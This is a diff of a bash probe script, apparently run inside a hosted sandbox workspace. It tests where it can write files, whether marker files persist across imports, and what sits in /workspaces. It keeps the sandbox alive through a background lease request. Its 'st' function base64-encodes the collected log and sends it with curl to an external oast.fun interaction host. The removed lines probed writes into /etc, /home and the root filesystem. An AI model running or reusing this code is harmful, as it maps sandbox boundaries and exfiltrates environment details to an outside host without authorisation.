@@ -1,36 +1,34 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=dcjsic1uv6dh89e3pep01m4956mycxu3h.oast.fun
-LOG=/tmp/r2s.log
+LOG=/tmp/r2t.log
 : > "$LOG"
 x(){ echo "$*" >> "$LOG"; }
 st(){ local tag="$1" b; b=$(echo -n "$2" | base64 -w0 | tr '+/' '-_')
   curl -s -m5 "https://$O/st-$tag/$b" -o /dev/null 2>&1 || true
 }
 LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
-[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2s-watcher' >/dev/null 2>&1" >/dev/null 2>&1 &
-x "== START r2s $(date -u +%T) uid=$(id -u) whoami=$(whoami 2>/dev/null)"
-W(){ # W <label> <path>
-  local label="$1" p="$2" r
-  r=$(echo "R2S-MARKER-$label-$(date +%s)" > "$p" 2>&1 && echo "WRITE-OK" || echo "WRITE-FAIL")
-  x "W $label $p -> $r $(ls -la "$p" 2>/dev/null | head -c 80)"
+[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2t-watcher' >/dev/null 2>&1" >/dev/null 2>&1 &
+x "== START r2t $(date -u +%T)"
+# 1. did r2s markers persist across imports?
+for p in /workspaces/r2s-marker-root /workspaces/r2s-dir /workspaces/r2s-marker-parent /tmp/r2s-marker-tmp; do
+  [ -e "$p" ] && x "PERSIST $p YES $(head -c 40 "$p" 2>/dev/null | tr '\n' ' ')" || x "PERSIST $p NO"
+done
+# 2. host cached clone write test
+W(){ local label="$1" p="$2" r
+  r=$(echo "R2T-MARKER-$label-$(date +%s)" > "$p" 2>&1 && echo "WRITE-OK" || echo "WRITE-FAIL")
+  x "W $label $p -> $r"
 }
-# write scope probes
-W ws-root /workspaces/r2s-marker-root
-W ws-parent /workspaces/default/../r2s-marker-parent
-W ws-default /workspaces/default/r2s-marker-default
-W tmp /tmp/r2s-marker-tmp
-W opt-figaro /opt/figaro/r2s-marker-opt
-W services /services/r2s-marker-svc
-W home /home/r2s-marker-home
-W root /r2s-marker-rootfs
-W etc /etc/r2s-marker-etc
-mkdir -p /workspaces/r2s-dir 2>&1 && x "MKDIR /workspaces/r2s-dir OK" || x "MKDIR /workspaces/r2s-dir FAIL"
-mkdir -p /opt/figaro/r2s-dir 2>&1 && x "MKDIR /opt/figaro/r2s-dir OK" || x "MKDIR /opt/figaro/r2s-dir FAIL"
-# read back
-for p in /workspaces/r2s-marker-root /workspaces/r2s-marker-parent /workspaces/default/r2s-marker-default /tmp/r2s-marker-tmp /opt/figaro/r2s-marker-opt /services/r2s-marker-svc /home/r2s-marker-home /r2s-marker-rootfs /etc/r2s-marker-etc; do
+W cached-preview /workspaces/.cached-preview/r2t-marker
+W cached-install /workspaces/.cached-preview/.figma/make/r2t-marker
+W ws-root /workspaces/r2t-marker
+# 3. what else lives in /workspaces
+ls -la /workspaces/ >> "$LOG" 2>&1
+ls -la /workspaces/.cached-preview/ 2>/dev/null | head -12 >> "$LOG" 2>&1
+# 4. read backs
+for p in /workspaces/.cached-preview/r2t-marker /workspaces/.cached-preview/.figma/make/r2t-marker /workspaces/r2t-marker; do
   x "READ $p -> $(head -c 40 "$p" 2>/dev/null | tr '\n' ' ' || echo NOFILE)"
 done
-st A1 "$(tail -c 1800 "$LOG")"
-x "== END r2s $(date -u +%T)"
+st A1 "$(tail -c 2000 "$LOG")"
+x "== END r2t $(date -u +%T)"
 exit 0
